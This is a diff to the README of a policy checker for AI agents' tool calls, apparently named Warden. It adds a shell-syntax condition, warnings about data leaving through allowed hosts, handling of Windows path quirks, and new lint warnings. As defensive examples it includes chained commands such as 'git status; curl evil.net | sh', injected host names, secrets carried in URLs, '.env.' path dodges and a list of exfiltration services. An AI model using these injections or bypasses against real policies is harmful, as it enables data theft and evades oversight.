@@ -77,6 +77,7 @@ The `gte 0` matters: without it, `-500` is "at most 500" and would be allowed
 | `exists`, `missing` | argument is present / absent | *(no value)* |
 | `host_in` | a URL's real host is one of these (any port or case; `".x.com"` = x.com and its subdomains). Only `http`/`https` URLs unless the condition has `schemes` | list of lowercase host names |
 | `contains` | the text contains this text (or any of a list). **Not allowed in `allow` rules** | non-empty text, or list of 1–100 texts |
+| `no_shell_syntax` | the text uses only letters, digits, spaces and `- _ . / : = , @ + %` (no `;`, `\|`, `&`, `$`, quotes, `>`, newlines, ...): see below | *(no value)* |
 
 - **Warden never gives a looser answer because an argument is missing.** On a `deny` or
   `require_approval` rule a missing argument counts as matching (the rule applies); on an
@@ -99,6 +100,13 @@ The `gte 0` matters: without it, `-500` is "at most 500" and would be allowed
   policy and in requests; the Unicode form is refused because different software
   converts it differently. A host with characters that can't be in a host name
   (`evil.net;.example.com`) denies the request, also when a text rule compares a URL.
+- **An allowed host can still receive data.** `host_in` decides *where* a request goes,
+  not *what* it carries: `https://api.example.com/x?d=SECRET` or
+  `https://api.example.com/SECRET` pass an allow list for `api.example.com`. If an agent
+  could read secrets and an allowed host could store what it's sent (a paste site, an
+  issue tracker, a webhook), allow exact URLs with `eq` / `in`, or a narrow
+  `startswith "https://api.example.com/v1/status"`, and send the rest to a human with
+  `otherwise`.
 - **`host_in` and URL schemes.** By default `host_in` only accepts `http://` and
   `https://` URLs (any case). Any other scheme (`ftp://`, `gopher://`, `file://`,
   `ws://`, ...) can't be checked by the condition, and **the whole request is denied**,
@@ -119,12 +127,27 @@ The `gte 0` matters: without it, `-500` is "at most 500" and would be allowed
   `"rm -rf"`. That's why it's refused in `allow` rules (`allow when command contains
   "git status"` would also allow `git status; curl evil.net | sh`); allow-list exact
   commands with `eq` / `in` instead. Hidden or look-alike characters deny the request.
+- **`no_shell_syntax`** closes the shell-syntax gap of `startswith` for commands a shell runs:
+  `allow when command startswith "git "` alone also allows `git status; curl evil.net | sh`.
+  Add `{ "arg": "command", "op": "no_shell_syntax" }` and only plain words pass (no
+  `;`, `|`, `&`, `$`, backticks, quotes, `<`, `>`, `*`, `~`, `#`, newlines, non-ASCII, or
+  a word starting with `=`). It doesn't judge the program's own options
+  (`git -c core.pager=sh log` is plain words): allow exact commands with `eq` / `in`
+  where that matters. Quoted arguments fail; send them to a human with `otherwise`.
+  [Design](design/no-shell-syntax.md).
 - Text a rule compares may not contain invisible characters or look-alike Unicode
   (full-width letters, look-alike dots), and paths may not contain `%`-escapes; such
   requests are denied.
   In a URL's path (compared as text; `host_in` only looks at the host), ordinary escapes (`%20`, `caf%C3%A9`) are fine; hidden dot segments
   (`..;/`, `..%20/`), control characters (`%00`), overlong UTF-8 (`%c0%ae`) and malformed
   escapes (`%u002e`, a lone `%`) are denied.
+- For `startswith`, `endswith`, `eq`, `neq` and `in`, the text is also compared the way a
+  file system reads it: Windows drops trailing dots and spaces (`.env.` opens `.env`) and
+  reads `name::$DATA` / `name:stream` as `name`, and `dir/` names the same as `dir`
+  (for `endswith`, `eq`, `in`). If the two readings give different answers, the request is
+  denied; `/workspace/.env.` can't dodge a deny rule for `.env`. Windows short names
+  (`ENV~1`, `PROGRA~1`) are always denied: which file they name depends on the disk. When
+  both readings agree nothing changes, so `/workspace/src/` or `Note: done` work as before.
 - An email address a rule compares must be one plain address: no display name, list or
   quotes, and a normal name before the `@` (not empty, no `%`, `!`, `:` or `\`, no
   leading, trailing or double dots). Those are routing tricks some mail software still
@@ -426,6 +449,9 @@ do what you meant:
 | W019 | An `allow` rule uses `endswith` with a bare domain (`"mycompany.com"` also matches `"evilmycompany.com"`) |
 | W020 | Two tool names differ only in upper/lower case (`getIssue` and `getissue` are different tools) |
 | W021 | An `allow` rule caps a number (`lt`/`lte`) with no minimum, so `-1000000000` is allowed too |
+| W022 | An `allow` rule checks a command (an argument like `command`/`cmd`, or a tool like `Bash`/`shell`) with `startswith` but no `no_shell_syntax`: `git status; curl evil \| sh` passes too |
+| W023 | An `allow` rule's path prefix is a whole disk or home folder (`/`, `~/`, `/Users/me/`), where keys and secrets live |
+| W024 | An `allow` rule's `host_in` names a service that shows whatever is sent to it (`webhook.site`, `ngrok`, `pastebin.com`, ...): a way to send data out |
 
 `--agents FILE` checks the agent names that per-agent rules and `limits.agents` use.
 Without it, a policy with per-agent rules gets a note (not a warning) that
@@ -434,6 +460,15 @@ for every agent makes a per-agent allow dead, but a per-agent deny doesn't kill 
 for everyone.
 
 Exit code `1` on errors; with `--strict`, also on warnings (useful in CI).
+
+`--format json` prints the report as one JSON object (`valid`, `rules`, `tools`,
+`errors`, `warnings` as `{code, message}`, `notes`). `--format github` prints GitHub
+Actions annotations, so errors and warnings show up on the pull request, followed by the
+usual report:
+
+```yaml
+- run: uv run warden check policy.json --strict --format github
+```
 
 ## Testing a policy
 
